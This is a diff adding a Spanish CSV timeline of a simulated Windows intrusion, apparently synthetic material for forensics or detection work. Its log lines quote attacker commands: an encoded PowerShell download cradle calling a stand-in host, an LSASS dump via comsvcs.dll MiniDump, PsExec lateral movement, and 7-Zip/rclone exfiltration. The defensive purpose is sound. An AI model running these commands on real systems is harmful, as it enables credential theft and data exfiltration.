@@ -1,0 +1,31 @@
+timestamp,fuente,host,evento
+2026-11-16T16:40:00.000Z,windows,PC-ADM-07,Inicio de sesión de adm.soporte (tipo 10) desde 10.20.10.90 (PC-SOPORTE-01)
+2026-11-17T08:52:31.000Z,correo,pasarela-correo,Correo de facturas@proveedor-metal.example a lortega@talleresorbe.example: «Factura pendiente 2026-1187» con Factura_2026-1187.docm (delivered)
+2026-11-17T09:13:58.000Z,windows,PC-ADM-07,"Proceso WINWORD.EXE (padre OUTLOOK.EXE): ""WINWORD.EXE"" /n ""C:\Users\lortega\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\7QK2M1ZD\Factura_2026-1187.docm"" /o """""
+2026-11-17T09:14:06.000Z,windows,PC-ADM-07,Proceso powershell.exe (padre WINWORD.EXE): powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGUAeABhAG0AcABsAGUALwBzAC4AcABzADEAJwApAA==  [decodificado: IEX (New-Object Net.WebClient).DownloadString('http://cdn-update.example/s.ps1')]
+2026-11-17T09:14:07.000Z,proxy,PC-ADM-07,GET http://cdn-update.example/s.ps1 → 200 (0.00 MB) UA=Mozilla/5.0 (Windows NT; Win
+2026-11-17T09:14:40.000Z,proxy,PC-ADM-07,GET http://cdn-update.example/updsvc.exe → 200 (0.32 MB) UA=Mozilla/5.0 (Windows NT; Win
+2026-11-17T09:14:41.000Z,windows,PC-ADM-07,Fichero creado: C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe
+2026-11-17T09:14:44.000Z,windows,PC-ADM-07,"Proceso updsvc.exe (padre powershell.exe): ""C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe"""
+2026-11-17T09:15:02.000Z,windows,PC-ADM-07,Registro: HKU\S-1-5-21-3311-1007\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveSync = C:\Users\lortega\AppData\Roaming\Microsoft\updsvc.exe
+2026-11-17T09:15:10.000Z,proxy,PC-ADM-07,Balizamiento HTTPS: 125 POST a https://cdn-update.example/api/v2/sync hasta las 11:19:06 (≈ uno por minuto)
+2026-11-17T09:16:07.000Z,windows,PC-ADM-07,Sysmon registra 38 conexiones de updsvc.exe a cdn-update.example (203.0.113.45:443) hasta las 11:18:07
+2026-11-17T09:31:12.000Z,windows,PC-ADM-07,Proceso cmd.exe (padre updsvc.exe): cmd.exe /c whoami /all
+2026-11-17T09:31:21.000Z,windows,PC-ADM-07,"Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net group ""Domain Admins"" /domain"
+2026-11-17T09:31:30.000Z,windows,PC-ADM-07,Proceso cmd.exe (padre updsvc.exe): cmd.exe /c nltest /dclist:orbe.local
+2026-11-17T09:31:39.000Z,windows,PC-ADM-07,Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net view \\SRV-FILES01
+2026-11-17T09:31:48.000Z,windows,PC-ADM-07,Proceso cmd.exe (padre updsvc.exe): cmd.exe /c net session
+2026-11-17T09:46:51.000Z,windows,PC-ADM-07,"Proceso rundll32.exe (padre cmd.exe): rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\Users\Public\d.dmp full"
+2026-11-17T09:46:52.000Z,windows,PC-ADM-07,rundll32.exe abre C:\Windows\System32\lsass.exe con acceso 0x1FFFFF
+2026-11-17T09:46:55.000Z,windows,PC-ADM-07,Fichero creado: C:\Users\Public\d.dmp
+2026-11-17T09:49:20.000Z,proxy,PC-ADM-07,POST https://cdn-update.example/api/v2/upload → 200 (48.23 MB) UA=Mozilla/5.0 (Windows NT 10.0
+2026-11-17T10:04:37.000Z,windows,SRV-FILES01,Inicio de sesión de adm.soporte (tipo 3) desde 10.20.10.37 (PC-ADM-07)
+2026-11-17T10:04:37.200Z,windows,SRV-FILES01,Privilegios especiales para adm.soporte: SeDebugPrivilege SeBackupPrivilege SeTakeOwnershipPrivilege
+2026-11-17T10:04:39.000Z,windows,SRV-FILES01,Servicio instalado: PSEXESVC (%SystemRoot%\PSEXESVC.exe)
+2026-11-17T10:06:02.000Z,windows,SRV-FILES01,Fichero creado: C:\ProgramData\7za.exe
+2026-11-17T10:06:05.000Z,windows,SRV-FILES01,Fichero creado: C:\ProgramData\rclone.exe
+2026-11-17T10:06:08.000Z,windows,SRV-FILES01,Fichero creado: C:\ProgramData\rc.conf
+2026-11-17T10:12:18.000Z,windows,SRV-FILES01,Proceso 7za.exe (padre PSEXESVC.exe): C:\ProgramData\7za.exe a -mx1 -pOrb3!26 C:\ProgramData\bk.7z D:\Compartido\Ingenieria\*
+2026-11-17T10:36:50.000Z,windows,SRV-FILES01,Fichero creado: C:\ProgramData\bk.7z
+2026-11-17T10:38:02.000Z,windows,SRV-FILES01,Proceso rclone.exe (padre PSEXESVC.exe): C:\ProgramData\rclone.exe copy C:\ProgramData\bk.7z remote:bk --config C:\ProgramData\rc.conf --transfers 4 -q
+2026-11-17T10:38:05.000Z,proxy,SRV-FILES01,"Exfiltración: 46 PUT de 52 MB a https://files-share.example/upload/ hasta las 10:52:16, 2.41 GB en total, UA=rclone/v1.68.1"
